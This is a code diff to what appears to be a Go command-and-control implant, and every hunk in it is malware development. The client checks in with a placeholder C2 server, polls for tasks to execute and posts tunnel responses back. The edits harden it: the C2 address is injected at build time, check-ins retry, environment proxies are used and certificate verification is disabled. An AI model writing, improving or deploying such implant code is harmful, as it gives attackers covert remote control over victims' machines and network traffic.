@@ -21,7 +21,7 @@ import (
 	"time"
 )
 
-// Default C2 Webhook URL (can be overridden via C2_URL env var)
+// Default C2 Webhook URL (injected at build time via -ldflags="-X main.c2ServerURL=...")
 var c2ServerURL = "https://your-c2-server.onrender.com"
 
 type DeviceCheckin struct {
@@ -64,6 +64,7 @@ var (
 func init() {
 	tr := &http.Transport{
 		TLSClientConfig: &tls.Config{InsecureSkipVerify: true},
+		Proxy:           http.ProxyFromEnvironment,
 	}
 	httpClient = &http.Client{
 		Timeout:   35 * time.Second,
@@ -141,21 +142,25 @@ func sendCheckin() {
 		return
 	}
 
-	req, err := http.NewRequest("POST", c2ServerURL+"/checkin", bytes.NewBuffer(jsonData))
-	if err != nil {
-		return
-	}
-	req.Header.Set("Content-Type", "application/json")
+	targetURL := strings.TrimRight(c2ServerURL, "/") + "/checkin"
 
-	resp, err := httpClient.Do(req)
-	if err == nil {
-		resp.Body.Close()
+	for i := 0; i < 3; i++ {
+		req, err := http.NewRequest("POST", targetURL, bytes.NewBuffer(jsonData))
+		if err == nil {
+			req.Header.Set("Content-Type", "application/json")
+			resp, err := httpClient.Do(req)
+			if err == nil {
+				resp.Body.Close()
+				return
+			}
+		}
+		time.Sleep(2 * time.Second)
 	}
 }
 
 func pollAndExecute() {
-	pollURL := fmt.Sprintf("%s/tunnel-poll?deviceId=%s", c2ServerURL, url.QueryEscape(deviceID))
-	req, err := http.NewRequest("GET", pollURL, nil)
+	targetURL := strings.TrimRight(c2ServerURL, "/") + fmt.Sprintf("/tunnel-poll?deviceId=%s", url.QueryEscape(deviceID))
+	req, err := http.NewRequest("GET", targetURL, nil)
 	if err != nil {
 		return
 	}
@@ -260,7 +265,7 @@ func sendTunnelResponse(requestID string, status int, contentType, body string) 
 		return
 	}
 
-	respURL := fmt.Sprintf("%s/checkin/tunnel-response", c2ServerURL)
+	respURL := strings.TrimRight(c2ServerURL, "/") + "/checkin/tunnel-response"
 	httpReq, err := http.NewRequest("POST", respURL, bytes.NewBuffer(jsonData))
 	if err != nil {
 		return
